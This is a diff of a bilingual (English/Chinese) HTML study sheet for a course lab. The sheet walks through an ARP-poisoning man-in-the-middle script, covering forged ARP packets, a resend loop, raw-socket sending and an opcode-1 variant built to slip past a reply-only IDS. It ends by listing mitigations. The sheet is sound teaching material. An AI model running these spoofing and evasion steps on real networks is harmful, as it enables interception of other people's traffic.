 build_arp poison_alice.bin 2 "$MY_MAC" "$BOB_IP"   "$ALICE_MAC" "$ALICE_IP"
 build_arp poison_bob.bin   2 "$MY_MAC" "$ALICE_IP" "$BOB_MAC"   "$BOB_IP"</code></pre>
-<p class="bd"><b>python3 -c "…"</b> runs the code inline · <b>struct.pack('!HHBBH6s4s6s4s', …)</b> lays out the 28-byte ARP message: <code>!</code>=big-endian, <code>H</code>=2-byte (htype, ptype, opcode), <code>B</code>=1-byte (hlen, plen), <code>6s</code>=MAC, <code>4s</code>=IPv4 · <b>bytes.fromhex(…)</b> turns "aa:bb:…" into raw bytes, <b>bytes(map(int, ….split('.')))</b> turns "10.10.27.2" into 4 bytes. <br>Args to <code>build_arp</code>: outfile, opcode(2=reply), sender MAC, sender IP, target MAC, target IP.</p>
-<p class="zh">中文:struct.pack 按 ARP 格式把数值打包成 28 字节;fromhex 把 MAC 转字节,map(int, split('.')) 把 IP 转 4 字节。两条 poison:对 Alice 说「Bob=我 MAC」、对 Bob 说「Alice=我 MAC」。</p>
-<details class="why"><summary>Why doesn't poisoning Alice need Bob's real MAC?</summary><div class="inner">
-<p><b>A:</b> The lie lives in the <em>sender</em> fields (sender IP = Bob, sender MAC = me). The <em>target</em> is Alice. So to poison Alice I only need Alice's address and my own MAC — Bob's real MAC isn't part of this packet.</p>
-<p class="zh">中文:谎言在 sender 字段(送件 IP=Bob、送件 MAC=我),目标是 Alice;所以毒 Alice 只用到 Alice 的地址和我自己的 MAC,用不到 Bob 的真 MAC。</p>
+<table>
+  <tr><th>Token</th><th>Meaning</th><th>中文</th></tr>
+  <tr><td class="k">python3 -c "…"</td><td>run the code inline</td><td>直接执行引号内程序</td></tr>
+  <tr><td class="k">struct.pack('!HHBBH6s4s6s4s',…)</td><td>lay out the 28-byte ARP message (see below)</td><td>按 ARP 格式打包成 28 字节</td></tr>
+  <tr><td class="k">! &nbsp; H &nbsp; B &nbsp; 6s &nbsp; 4s</td><td>big-endian · 2-byte · 1-byte · 6-byte MAC · 4-byte IP</td><td>大端 · 2字节 · 1字节 · 6字节MAC · 4字节IP</td></tr>
+  <tr><td class="k">bytes.fromhex(sha.replace(':',''))</td><td>"aa:bb:…" → raw 6 bytes</td><td>MAC 转 6 字节</td></tr>
+  <tr><td class="k">bytes(map(int, spa.split('.')))</td><td>"10.10.27.2" → raw 4 bytes</td><td>IP 转 4 字节</td></tr>
+  <tr><td class="k">"$@"</td><td>pass all 6 shell args into the Python code</td><td>把 6 个参数传进 Python</td></tr>
+</table>
+<p class="bd"><code>build_arp</code> args = outfile · opcode(2=reply) · sender MAC · sender IP · target MAC · target IP.</p>
+<details><summary>Why doesn't poisoning Alice need Bob's real MAC?</summary><div class="inner">
+<p><b>A:</b> The lie is in the <em>sender</em> fields (sender IP = Bob, sender MAC = me); the <em>target</em> is Alice. So I only need Alice's address and my own MAC — Bob's real MAC isn't part of this packet.</p>
+<p class="zh">中文:谎言在 sender 字段(送件 IP=Bob、送件 MAC=我),目标是 Alice;所以只用 Alice 地址和我自己的 MAC。</p>
 </div></details>
-<details class="why"><summary>Why opcode 2 (reply)?</summary><div class="inner">
-<p><b>A:</b> A reply is the normal "IP X is at MAC Y" announcement that a host caches. Sending unsolicited replies is the classic poisoning method. (The bonus swaps this to a request — see section 6.)</p>
-<p class="zh">中文:reply 就是「IP X 在 MAC Y」的正常通告,主机会缓存;发没人问的 reply 是经典投毒法。(Bonus 改成 request,见第 6 节。)</p>
+<details><summary>Why opcode 2 (reply)?</summary><div class="inner">
+<p><b>A:</b> A reply is the normal "IP X is at MAC Y" announcement a host caches. Unsolicited replies are the classic poisoning method. (Bonus swaps to a request — section 6.)</p>
+<p class="zh">中文:reply 是「IP X 在 MAC Y」的正常通告,主机会缓存;发没人问的 reply 是经典投毒法。(Bonus 改成 request。)</p>
 </div></details>
+</div>
 
-<h3>Part 4 — Protect my own ARP cache</h3>
+<div class="step">
+<h4>Part 4 — Protect my own ARP cache</h4>
 <pre><code>sudo arp -i "$IFACE" -s "$ALICE_IP" "$ALICE_MAC"
 sudo arp -i "$IFACE" -s "$BOB_IP"   "$BOB_MAC"</code></pre>
-<p class="bd"><b>arp -i eth1 -s &lt;ip&gt; &lt;mac&gt;</b> adds a <b>static</b> entry (<code>-s</code>): a fixed IP→MAC mapping that never expires and can't be overwritten by incoming ARP.</p>
-<p class="zh">中文:<code>-s</code> 新增静态项,固定 IP→MAC,不过期、不被外来 ARP 覆写。</p>
-<details class="why"><summary>Why pin static entries on my own machine?</summary><div class="inner">
-<p><b>A:</b> To forward a packet onward I need the victims' <em>real</em> MACs. While I'm flooding lies onto the segment, I don't want my own cache disturbed — a static entry guarantees my forwarding always targets the real Alice and Bob.</p>
-<p class="zh">中文:转发要用对方真实 MAC;我在网段上狂发谎言时,不想自己的缓存被搅乱——静态项保证我转发永远指向真正的 Alice/Bob。</p>
+<table>
+  <tr><th>Token</th><th>Meaning</th><th>中文</th></tr>
+  <tr><td class="k">arp -i eth1 -s &lt;ip&gt; &lt;mac&gt;</td><td>add a <b>static</b> entry: fixed IP→MAC, never expires, can't be overwritten</td><td>加静态项:固定映射,不过期、不被覆写</td></tr>
+</table>
+<details><summary>Why pin static entries on my own machine?</summary><div class="inner">
+<p><b>A:</b> Forwarding needs the victims' <em>real</em> MACs. While I flood lies onto the segment I don't want my own cache disturbed — static entries guarantee my forwarding always targets the real Alice and Bob.</p>
+<p class="zh">中文:转发要用对方真实 MAC;我在网段狂发谎言时不想自己缓存被搅乱——静态项保证我转发永远指向真正的 Alice/Bob。</p>
 </div></details>
+</div>
 
-<h3>Part 5 — Cleanup on Ctrl+C</h3>
+<div class="step">
+<h4>Part 5 — Cleanup on Ctrl+C</h4>
 <pre><code>cleanup() {
   sudo arp -i "$IFACE" -d "$ALICE_IP" 2&gt;/dev/null
   sudo arp -i "$IFACE" -d "$BOB_IP"   2&gt;/dev/null
   exit 0
 }
 trap cleanup INT TERM</code></pre>
-<p class="bd"><b>arp -d &lt;ip&gt;</b> deletes an entry (<code>-d</code>) · <b>2&gt;/dev/null</b> hides errors (e.g. if already gone) · <b>trap cleanup INT TERM</b> runs <code>cleanup</code> when the script receives Ctrl+C (SIGINT) or kill (SIGTERM).</p>
-<p class="zh">中文:<code>-d</code> 删项;<code>2&gt;/dev/null</code> 丢掉错误;trap 在 Ctrl+C/终止时先跑 cleanup 再退出。</p>
-<details class="why"><summary>Why do Alice and Bob recover even though I only delete my own entries?</summary><div class="inner">
-<p><b>A:</b> I can't delete entries in <em>their</em> caches. But once I stop the loop, nothing keeps the lie fresh, and their normal ~10s ARP traffic re-resolves the real mapping within about a minute. Deleting my static entries just restores my own machine.</p>
-<p class="zh">中文:我删不了「他们」缓存里的项;但我一停循环,谎言没人续命,他们每 ~10 秒的真实 ARP 会在约一分钟内学回真 MAC。删静态项只是还原我自己这台。</p>
+<table>
+  <tr><th>Token</th><th>Meaning</th><th>中文</th></tr>
+  <tr><td class="k">arp -d &lt;ip&gt;</td><td>delete an ARP entry</td><td>删 ARP 项</td></tr>
+  <tr><td class="k">2&gt;/dev/null</td><td>hide errors (e.g. already gone)</td><td>隐藏错误</td></tr>
+  <tr><td class="k">trap cleanup INT TERM</td><td>run <code>cleanup</code> on Ctrl+C (SIGINT) or kill (SIGTERM)</td><td>Ctrl+C/终止时先跑 cleanup</td></tr>
+</table>
+<details><summary>Why do Alice and Bob recover even though I only delete my own entries?</summary><div class="inner">
+<p><b>A:</b> I can't delete entries in <em>their</em> caches. But once the loop stops, nothing keeps the lie fresh, and their normal ~10s ARP re-resolves the real mapping within about a minute. Deleting my static entries just restores my own machine.</p>
+<p class="zh">中文:删不了他们缓存里的项;但我一停循环,谎言没人续命,他们每 ~10 秒真实 ARP 会在约一分钟内学回真 MAC。删静态项只还原我自己。</p>
 </div></details>
+</div>
 
-<h3>Part 6 — Poison loop</h3>
+<div class="step">
+<h4>Part 6 — Poison loop</h4>
 <pre><code>while true; do
   sudo raw_packet "$IFACE" "$ALICE_MAC" 0x0806 poison_alice.bin
   sudo raw_packet "$IFACE" "$BOB_MAC"   0x0806 poison_bob.bin
   sleep 2
 done</code></pre>
-<p class="bd"><b>while true; do … done</b> loops forever · <b>raw_packet eth1 &lt;dstMAC&gt; 0x0806 &lt;file&gt;</b> sends one frame: interface, Ethernet destination MAC, EtherType <code>0x0806</code> (ARP), payload file · <b>sleep 2</b> waits 2s between rounds.</p>
-<p class="zh">中文:无限循环;raw_packet 四参数=网卡/目的MAC/EtherType(0x0806=ARP)/payload 文件;sleep 2 每轮隔 2 秒。</p>
-<details class="why"><summary>Why resend every 2 seconds instead of once?</summary><div class="inner">
-<p><b>A:</b> ARP cache entries expire (tens of seconds), and Alice and Bob keep exchanging genuine ARP that overwrites my lie. Resending keeps the poisoned mapping in place so I stay in the middle.</p>
-<p class="zh">中文:ARP 缓存会过期,Alice/Bob 的真实 ARP 又不断覆盖我的谎言;循环重发才能维持毒化、保持中间人。</p>
+<table>
+  <tr><th>Token</th><th>Meaning</th><th>中文</th></tr>
+  <tr><td class="k">while true; do … done</td><td>loop forever</td><td>无限循环</td></tr>
+  <tr><td class="k">raw_packet eth1 &lt;dstMAC&gt; 0x0806 &lt;file&gt;</td><td>send 1 frame: iface · dest MAC · EtherType ARP · payload file</td><td>发 1 帧:网卡·目的MAC·EtherType·payload</td></tr>
+  <tr><td class="k">sleep 2</td><td>wait 2s between rounds</td><td>每轮隔 2 秒</td></tr>
+</table>
+<details><summary>Why resend every 2 seconds instead of once?</summary><div class="inner">
+<p><b>A:</b> ARP cache entries expire (tens of seconds) and the real ARP between Alice and Bob keeps overwriting my lie. Resending keeps the poisoned mapping in place so I stay in the middle.</p>
+<p class="zh">中文:缓存会过期,真实 ARP 又不断覆盖我的谎言;循环重发才能维持毒化、保持中间人。</p>
 </div></details>
-<details class="why"><summary>Why <code>0x0806</code> here?</summary><div class="inner">
-<p><b>A:</b> That's the EtherType meaning "this Ethernet frame carries an ARP message". It is set in the frame header (by raw_packet), separate from the ARP Protocol Type <code>0x0800</code> inside the message, which says "ARP is resolving an IPv4 address".</p>
-<p class="zh">中文:0x0806 是 EtherType,表示「这帧装的是 ARP」,写在帧头;它和 ARP 消息内部的 Protocol Type 0x0800(表示「解析 IPv4」)是两回事。</p>
+<details><summary>Why <code>0x0806</code> here?</summary><div class="inner">
+<p><b>A:</b> It's the EtherType meaning "this frame carries ARP", set in the frame header. Separate from the ARP Protocol Type <code>0x0800</code> inside the message (which means "ARP is resolving an IPv4 address").</p>
+<p class="zh">中文:0x0806 是 EtherType(帧头),表示「这帧装 ARP」;和消息内部的 Protocol Type 0x0800(「解析 IPv4」)是两回事。</p>
 </div></details>
+</div>
 
 <!-- ============ 5 RAW_PACKET ============ -->
 <h2 id="rawpkt">5 · raw_packet.c in detail (Step 1–8)</h2>
@@ -299,46 +393,42 @@ done</code></pre>
   <tr><td class="k">1 args</td><td><code>eth1 &lt;dstMAC&gt; 0x0806 file</code></td><td>interface, Ethernet dest MAC, EtherType, payload file.</td></tr>
   <tr><td class="k">2 parse MAC</td><td><code>strtok</code>+<code>strtol</code></td><td>"AA:BB:…" → 6 bytes in <code>dst[6]</code>. This is the <em>Ethernet</em> dest MAC, not the ARP target MAC.</td></tr>
   <tr><td class="k">3 EtherType</td><td><code>strtol(…,16)</code></td><td>"0x0806" → number. (0x0800 IPv4, 0x0806 ARP, 0x86DD IPv6.)</td></tr>
-  <tr><td class="k">4 read payload</td><td><code>open</code>/<code>lseek</code>/<code>read</code></td><td>load the 28-byte ARP message from file; it has <em>no</em> Ethernet header.</td></tr>
-  <tr><td class="k">5 socket</td><td><code>socket(PF_PACKET, SOCK_DGRAM, htons(ETH_P_ALL))</code></td><td><strong>cooked mode</strong>: I give payload + link info, the kernel builds the Ethernet header.</td></tr>
-  <tr><td class="k">6 ifindex</td><td><code>ioctl(SIOCGIFINDEX)</code></td><td>get eth1's interface index so the kernel knows which NIC to send from.</td></tr>
-  <tr><td class="k">7 sockaddr_ll</td><td><code>sll_ifindex</code>, <code>sll_halen=6</code>, <code>sll_addr=dst</code></td><td>fill the link-layer send address. <code>sll_addr</code> = Ethernet <strong>destination</strong> MAC; source MAC is filled by the kernel.</td></tr>
-  <tr><td class="k">8 send</td><td><code>sendto(…)</code></td><td>send exactly one frame; kernel prepends src MAC + dst MAC + EtherType.</td></tr>
+  <tr><td class="k">4 read payload</td><td><code>open</code>/<code>lseek</code>/<code>read</code></td><td>load the 28-byte ARP message; it has <em>no</em> Ethernet header.</td></tr>
+  <tr><td class="k">5 socket</td><td><code>socket(PF_PACKET, SOCK_DGRAM, htons(ETH_P_ALL))</code></td><td><strong>cooked mode</strong>: I give payload + link info, kernel builds the Ethernet header.</td></tr>
+  <tr><td class="k">6 ifindex</td><td><code>ioctl(SIOCGIFINDEX)</code></td><td>get eth1's index so the kernel knows which NIC to send from.</td></tr>
+  <tr><td class="k">7 sockaddr_ll</td><td><code>sll_ifindex</code>, <code>sll_halen=6</code>, <code>sll_addr=dst</code></td><td><code>sll_addr</code> = Ethernet <strong>destination</strong> MAC; source MAC is filled by the kernel.</td></tr>
+  <tr><td class="k">8 send</td><td><code>sendto(…)</code></td><td>send one frame; kernel prepends src MAC + dst MAC + EtherType.</td></tr>
 </table>
 <p class="zh">中文:核心是 <code>SOCK_DGRAM</code>(cooked)——乙太头交给内核,我只给 payload。<code>sll_addr</code> 是以太「目的」MAC,源 MAC 内核补。目的 MAC(以太头)≠ ARP payload 里的 Target MAC。两处小瑕疵可提:第 43 行应用 <code>&gt;=</code>;第 58 行前缀检查不严谨。</p>
-<details class="why"><summary>Why SOCK_DGRAM and not SOCK_RAW?</summary><div class="inner">
-<p><b>A:</b> With <code>SOCK_RAW</code> I'd have to build the whole Ethernet header myself. <code>SOCK_DGRAM</code> ("cooked") lets the kernel build it from the <code>sockaddr_ll</code> I fill in — so the payload file carries only the ARP message, which is simpler and less error-prone.</p>
-<p class="zh">中文:SOCK_RAW 要自己拼整个乙太头;SOCK_DGRAM(cooked)由内核按 sockaddr_ll 补头,payload 只放 ARP,更简单、不易错。</p>
+<details><summary>Why SOCK_DGRAM and not SOCK_RAW?</summary><div class="inner">
+<p><b>A:</b> With <code>SOCK_RAW</code> I'd build the whole Ethernet header myself. <code>SOCK_DGRAM</code> ("cooked") lets the kernel build it from the <code>sockaddr_ll</code> I fill in — so the payload file carries only the ARP message. Simpler, less error-prone.</p>
+<p class="zh">中文:SOCK_RAW 要自己拼整个乙太头;SOCK_DGRAM(cooked)由内核按 sockaddr_ll 补头,payload 只放 ARP。</p>
 </div></details>
 </div>
 
 <!-- ============ 6 BONUS ============ -->
-<h2 id="bonus">6 · Bonus — request vs reply</h2>
+<h2 id="bonus">6 · Bonus — the single difference from the reply attack</h2>
+<div class="key"><strong>The only change:</strong> the ARP <strong>opcode</strong> goes from <code>2</code> (reply) to <code>1</code> (request). The target MAC becomes all-zeros as a natural consequence of that (a request has no known target MAC). Discovery, static entries, forwarding, the loop and cleanup are <strong>byte-for-byte identical</strong>.</div>
+<pre><code># reply version:
+build_arp poison_alice.bin 2 "$MY_MAC" "$BOB_IP" "$ALICE_MAC"        "$ALICE_IP"
+# bonus request version:
+build_arp poison_alice.bin 1 "$MY_MAC" "$BOB_IP" 00:00:00:00:00:00   "$ALICE_IP"</code></pre>
 <div class="cmp">
   <div><h4 style="color:var(--accent)">Reply (normal)</h4><p>Opcode <strong>2</strong>, target MAC = victim's real MAC. A reply-watching IDS catches it.</p></div>
-  <div><h4 style="color:var(--warn)">Request (bonus)</h4><p>Opcode <strong>1</strong>, target MAC = all zeros. The IDS ignores requests, but the sender fields still poison.</p></div>
+  <div><h4 style="color:var(--warn)">Request (bonus)</h4><p>Opcode <strong>1</strong>, target MAC = zeros. The IDS ignores requests; the sender fields still poison.</p></div>
 </div>
-<table>
-  <tr><th>Field</th><th>Reply</th><th>Request (bonus)</th></tr>
-  <tr><td class="k">Opcode</td><td>2</td><td>1</td></tr>
-  <tr><td class="k">Target MAC (THA)</td><td>victim's real MAC</td><td>00:00:00:00:00:00</td></tr>
-  <tr><td class="k">Sender IP / MAC (the lie)</td><td>peer IP @ my MAC</td><td>same</td></tr>
-  <tr><td class="k">Everything else</td><td colspan="2" style="text-align:center">identical</td></tr>
-</table>
-<p>In the build call the only change is the opcode and the target MAC:</p>
-<pre><code>build_arp poison_alice.bin 1 "$MY_MAC" "$BOB_IP" 00:00:00:00:00:00 "$ALICE_IP"</code></pre>
 
-<details class="why" open><summary>Why is the target MAC set to 00:00:00:00:00:00 in a request?</summary><div class="inner">
-<p><b>A:</b> An ARP <em>request</em> means "I don't know the target's MAC yet — that's what I'm asking for." So by convention the Target MAC (THA) field is left as all zeros; the sender is literally asking to be told it. It doesn't matter for the attack because the poisoning comes from the <em>sender</em> fields (sender IP + sender MAC), which carry the lie — the receiver reads those and updates its cache regardless of what THA holds.</p>
-<p class="zh">中文:ARP request 的含义就是「我还不知道对方 MAC,正在问」,所以 Target MAC(THA)按惯例填全 0。这对攻击没影响,因为毒化靠的是 sender 字段(送件 IP+送件 MAC),受害者读 sender 来更新缓存,跟 THA 填什么无关。</p>
+<h3>Why this works — the principle</h3>
+<p>A host updates its ARP cache from the <strong>sender fields</strong> (sender IP + sender MAC) of <em>any</em> ARP message it processes — request or reply. RFC 826: if it already has an entry for that sender IP, it overwrites the MAC. The opcode only labels the packet "question" vs "answer"; it does <strong>not</strong> decide whether the cache is updated. So a request carrying "sender IP = Bob, sender MAC = me" poisons Alice exactly like a reply would — but a reply-only IDS never inspects opcode-1 packets.</p>
+<p class="zh">中文:主机用「任意 ARP 的 sender 字段」更新缓存(RFC 826:已有该 IP 项就覆盖 MAC)——request 或 reply 都一样。opcode 只标「问/答」,不决定是否更新缓存。所以带「送件 IP=Bob、送件 MAC=我」的 request 和 reply 一样能毒 Alice,而 reply-IDS 根本不查 opcode=1 的包。</p>
+
+<details open><summary>Why is the target MAC 00:00:00:00:00:00 in a request?</summary><div class="inner">
+<p><b>A:</b> A request literally means "I don't know the target's MAC yet — tell me." So by convention the Target MAC (THA) is left all-zeros. It doesn't matter for the attack: the poisoning comes from the sender fields, which the receiver reads regardless of what THA holds.</p>
+<p class="zh">中文:request 的含义就是「我还不知道对方 MAC,正在问」,所以 THA 按惯例填全 0。对攻击无影响,毒化靠 sender 字段,受害者读 sender 来更新,跟 THA 无关。</p>
 </div></details>
-<details class="why"><summary>Why does a request poison if the IDS only watches replies?</summary><div class="inner">
-<p><b>A:</b> A host updates its cache from the sender fields of <em>any</em> ARP message, request or reply. The opcode only changes how the packet is classified — a reply-only IDS simply never inspects my opcode-1 packets, yet they still write my MAC into the victims' caches.</p>
-<p class="zh">中文:主机用「任意 ARP 的 sender 字段」更新缓存,request 一样生效;opcode 只决定分类,reply-IDS 根本不查我的 request,却照样把我的 MAC 写进对方缓存。</p>
-</div></details>
-<details class="why"><summary>Alice and Bob reply to my request — does that expose me?</summary><div class="inner">
-<p><b>A:</b> No. Those replies are Alice and Bob genuinely answering a request addressed to them — normal, un-forged replies. The IDS sees only legitimate replies from the real hosts; every packet <em>I</em> send is a request, so there's nothing forged for it to flag.</p>
-<p class="zh">中文:不会。那些 reply 是 Alice/Bob 对「发给它们的请求」做的正常、真实回应;IDS 只看到真主机的合法 reply,而我发的全是 request,没有可被标记的伪造包。</p>
+<details><summary>Do Alice/Bob replying to my request expose me?</summary><div class="inner">
+<p><b>A:</b> No. Those are Alice and Bob genuinely answering a request addressed to them — normal, un-forged replies. The IDS sees only legitimate replies from the real hosts; every packet <em>I</em> send is a request, so there's nothing forged to flag.</p>
+<p class="zh">中文:不会。那是 Alice/Bob 对「发给它们的请求」的正常真实回应;IDS 只看到真主机的合法 reply,我发的全是 request,没有可标记的伪造包。</p>
 </div></details>
 
 <p><strong>Mitigations:</strong> static ARP on hosts; Dynamic ARP Inspection + DHCP snooping on the switch (validates IP–MAC–port); port security; TLS/IPsec above the link layer. Root cause: ARP can't prove who sent a mapping.</p>
@@ -350,15 +440,15 @@ done</code></pre>
 <table>
   <tr><th>Command</th><th>What / why</th><th>中文</th></tr>
   <tr><td class="k">ssh … -p 1360</td><td>encrypted remote login to Mallory; <code>-p</code> = port</td><td>登进 Mallory;-p 指定端口</td></tr>
-  <tr><td class="k">rsync -avz -e 'ssh -p 1360'</td><td>copy files between Mallory and your PC</td><td>拉回交件;-a 保属性递回,-v 过程,-z 压缩,-e 指定 ssh</td></tr>
+  <tr><td class="k">rsync -avz -e 'ssh -p 1360'</td><td>copy files between Mallory and your PC</td><td>拉回交件;-a 保属性递回,-v 过程,-z 压缩</td></tr>
   <tr><td class="k">sudo</td><td>run as root; here only for ifconfig/tcpdump/arp/raw_packet</td><td>管理员权限,特权网络动作需要</td></tr>
 </table>
 
 <h3>Inspect / configure network</h3>
 <table>
   <tr><th>Command</th><th>What / why</th><th>中文</th></tr>
-  <tr><td class="k">ifconfig -a</td><td>list interfaces; find eth1 + my MAC; <code>-a</code> = all</td><td>显示网卡;-a 连未启用也列</td></tr>
-  <tr><td class="k">tcpdump -i -e -n -A -w -r</td><td>sniffer: <code>-i</code> iface, <code>-e</code> MAC header, <code>-n</code> numeric, <code>-A</code> ASCII, <code>-w</code> write file, <code>-r</code> read file</td><td>抓包;实验的「眼睛」</td></tr>
+  <tr><td class="k">ifconfig -a</td><td>list interfaces; find eth1 + MAC; <code>-a</code> = all</td><td>显示网卡;-a 连未启用也列</td></tr>
+  <tr><td class="k">tcpdump -i -e -n -A -w -r</td><td><code>-i</code> iface, <code>-e</code> MAC header, <code>-n</code> numeric, <code>-A</code> ASCII, <code>-w</code> write, <code>-r</code> read</td><td>抓包;实验的「眼睛」</td></tr>
   <tr><td class="k">arp -n / -s / -d</td><td>view / add static / delete ARP cache entry</td><td>看/钉静态/删 ARP 缓存</td></tr>
   <tr><td class="k">cat /proc/.../ip_forward</td><td>print a file; check forwarding (1 = on)</td><td>印出文件;查转发是否开</td></tr>
 </table>
@@ -375,9 +465,9 @@ done</code></pre>
 <table>
   <tr><th>Command</th><th>What / why</th><th>中文</th></tr>
   <tr><td class="k">strings</td><td>extract printable text from a binary (read the pcap)</td><td>从二进位抽可读文字</td></tr>
-  <tr><td class="k">grep -o / -a</td><td>filter matches; <code>-o</code> only match, <code>-a</code> treat binary as text</td><td>过滤匹配;-o 只印匹配,-a 当文本</td></tr>
+  <tr><td class="k">grep -o / -a</td><td>filter matches; <code>-o</code> only match, <code>-a</code> treat binary as text</td><td>过滤;-o 只印匹配,-a 当文本</td></tr>
   <tr><td class="k">sort -u</td><td>sort and dedupe</td><td>排序去重</td></tr>
-  <tr><td class="k">while/sleep</td><td>infinite loop; pause N seconds</td><td>无限循环;暂停 N 秒</td></tr>
+  <tr><td class="k">while / sleep</td><td>infinite loop; pause N seconds</td><td>无限循环;暂停 N 秒</td></tr>
   <tr><td class="k">Ctrl+C</td><td>SIGINT — stop the foreground program</td><td>中断,停前台程序</td></tr>
   <tr><td class="k">chmod +x / mkdir -p / cp</td><td>make executable / make folders (+parents) / copy</td><td>加执行权限 / 建目录含中间层 / 复制</td></tr>
   <tr><td class="k">dpkg -i / apt-get install -f</td><td>install .deb / fix dependencies (VPN client)</td><td>装 .deb / 修复相依(VPN)</td></tr>
@@ -388,6 +478,7 @@ done</code></pre>
 <h2 id="confuse">8 · Easily-confused concepts</h2>
 <table>
   <tr><th>Pair</th><th>Correct distinction</th></tr>
+  <tr><td class="k">Redirect vs forward</td><td>Poisoning redirects frames to me; forwarding (relaying on) is separate, decided by ip_forward.</td></tr>
   <tr><td class="k">Socket vs Ethernet</td><td>Socket is a programming API; Ethernet is a link-layer technology.</td></tr>
   <tr><td class="k">Kernel vs Socket</td><td>Kernel is the OS core; Socket is how a program uses the kernel's networking.</td></tr>
   <tr><td class="k">eth1 vs MAC</td><td>eth1 is the interface; MAC is the address that interface uses.</td></tr>
@@ -415,7 +506,7 @@ done</code></pre>
 </ul>
 </div>
 
-<p class="foot">ICS Lab 2 study &amp; defense prep · built from my notes, Writeup.md, mitm_script.sh and raw_packet.c · open in any browser.</p>
+<p class="foot">ICS Lab 2 study &amp; defense prep · Qingqing Huang · open in any browser.</p>
 </main>
 </body>
 </html>
